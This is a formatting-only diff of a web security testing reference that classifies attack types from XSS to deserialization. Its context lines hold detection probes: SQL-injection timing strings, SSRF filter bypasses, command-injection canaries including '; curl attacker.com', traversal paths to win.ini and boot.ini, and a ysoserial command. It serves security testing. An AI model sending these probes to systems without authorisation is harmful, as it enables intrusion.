@@ -1,6 +1,8 @@
 # Attack Vector Classification Reference
 
 ## Table of Contents
+
+
 1. [XSS Variants](#xss)
 2. [SQL Injection](#sqli)
 3. [SSRF](#ssrf)
@@ -20,7 +22,7 @@
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| ---|---|
 | Value reflected raw in HTML between tags | Reflected XSS (body context) |
 | Value reflected inside an HTML attribute | Reflected XSS (attribute context) |
 | Value stored and reflected to other users | Stored XSS |
@@ -30,12 +32,15 @@
 | Value in HTTP response header | Response splitting / header XSS |
 
 ### Context-Specific Trigger Questions
+
+
 - Does `<` appear raw in the response source, or is it HTML-encoded (`&lt;`)?
 - Does `"` appear raw or encoded (`&quot;`)?
 - Is the reflection inside a JS string (between quotes)? Look for `var x = "FUZZ";`
 - Is the reflection in a JSON value returned to a client-side script?
 
 ### Classification Output
+
 ```
 Context: HTML body → vectors: tag injection, event handler injection
 Context: HTML attribute → vectors: attribute breakout, event handler
@@ -59,6 +64,7 @@ Context: URL parameter passed to href/src → vectors: javascript: URI
 | Login bypassed with `' OR '1'='1` | Auth bypass SQLi |
 
 ### DB Fingerprinting Probes
+
 Send these to identify the database engine:
 ```
 MySQL:      ' AND SLEEP(3)--
@@ -69,6 +75,8 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 ```
 
 ### Classification Checklist
+
+
 - [ ] Is the parameter used in a WHERE clause (most common)?
 - [ ] Is it used in ORDER BY? (`ORDER BY 1` vs `ORDER BY 999`)
 - [ ] Is it used in LIMIT/OFFSET? (numeric injection)
@@ -91,6 +99,7 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 | File:// or dict:// URIs processed | Protocol confusion SSRF |
 
 ### Detection Probes (Blind-Safe)
+
 Use a Burp Collaborator / interactsh URL:
 ```
 http://your-collaborator-id.oastify.com/ssrf-probe
@@ -101,6 +110,7 @@ http://[::1]:80/
 ```
 
 ### Bypass Patterns for URL Filters
+
 ```
 http://127.0.0.1           → blocked
 http://127.1                → often bypassed
@@ -125,6 +135,7 @@ http://localhost            → hostname alias
 | Error mentioning template engine name | Direct engine identification |
 
 ### Engine Fingerprinting Decision Tree
+
 ```
 {{7*7}} → 49?
   YES → try {{7*'7'}}
@@ -147,9 +158,10 @@ http://localhost            → hostname alias
 | Shell metachar causes error or delay | Classic command injection |
 | `; sleep 5` causes time delay | Blind time-based |
 | OOB callback with `; curl attacker.com` | Blind OOB |
-| `| whoami` output appears in response | Reflected command injection |
+| ` | whoami` output appears in response | Reflected command injection |
 
 ### Detection Canaries (Time-Based, Low-Risk)
+
 ```
 ; sleep 5
 | sleep 5
@@ -159,6 +171,7 @@ $(sleep 5)
 ```
 
 ### Shell Metachar Test Order
+
 ```
 ;   →   |   →   &   →   `   →   $()   →   \n (newline)   →   %0a
 ```
@@ -178,6 +191,7 @@ $(sleep 5)
 | Base64 content returned | PHP base64 wrapper `php://filter` |
 
 ### Traversal Depth Probes
+
 ```
 ../
 ../../
@@ -189,6 +203,7 @@ $(sleep 5)
 ```
 
 ### Windows Path Probes
+
 ```
 ..\..\..\windows\win.ini
 ..\..\..\..\boot.ini
@@ -210,6 +225,7 @@ $(sleep 5)
 | Blind OOB callback from entity | Blind XXE |
 
 ### Basic Detection Payload
+
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE test [<!ENTITY xxe "vuln0probe1">]>
@@ -237,6 +253,8 @@ Then escalate:
 | Role/permission parameter in request | Parameter-based access control |
 
 ### Detection Steps
+
+
 1. Create two user accounts (User A, User B)
 2. User A creates/owns a resource → capture its ID
 3. Log in as User B
@@ -256,6 +274,7 @@ Then escalate:
 | `Host:` changes redirects or email links | Virtual hosting / password reset poison |
 
 ### CRLF Probe
+
 ```
 param=%0d%0aX-Injected-Header:%20vuln0probe1
 ```
@@ -276,6 +295,7 @@ Check response headers for `X-Injected-Header`.
 | YAML processed server-side | YAML deserialization |
 
 ### Safe Detection (Java)
+
 Use ysoserial's `URLDNS` gadget — triggers a DNS lookup only, no code execution:
 ```
 java -jar ysoserial.jar URLDNS "http://your-collaborator.oastify.com" | base64
@@ -297,7 +317,9 @@ Replace the original serialized blob with this value. If OOB DNS fires → vulne
 | Race condition on balance/stock | Race condition |
 
 ### Detection Approach
+
 Business logic flaws require understanding *intended* behavior first. Ask:
+
 - What is the feature supposed to do?
 - What constraints should the application enforce?
 - Can those constraints be bypassed by modifying values, skipping steps, or repeating actions?
